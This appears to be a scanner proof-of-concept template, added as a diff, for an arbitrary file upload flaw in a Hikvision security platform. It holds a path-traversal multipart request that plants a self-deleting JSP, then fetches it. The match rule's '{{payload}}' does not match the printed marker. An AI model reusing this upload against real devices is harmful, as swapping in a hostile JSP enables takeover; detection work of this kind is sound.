@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2358
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /center/api/files;.js
+    Headers: 'Content-Type: multipart/form-data; boundary=----Tss123'
+    PostData: |-
+      ------Tss123
+      Content-Disposition: form-data; name="upload";filename="../../../../../bin/tomcat/apache-tomcat/webapps/clusterMgr/Tss123.jsp"
+      Content-Type:image/jpeg
+
+      <%out.println("Tss123");new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+      ------Tss123--
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /clusterMgr/Tss123.jsp;.js
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: '{{payload}}'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - hikvision
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康威视-综合安防管理平台-files--任意文件上传-1_poc
+    Description: |-
+      判定依据：状态码 200；响应体包含 {{payload}}（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: hikvision-js-files-upload
+  en:
+    Name: hikvision-js-files-upload
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "{{payload}}".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Hikvision
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
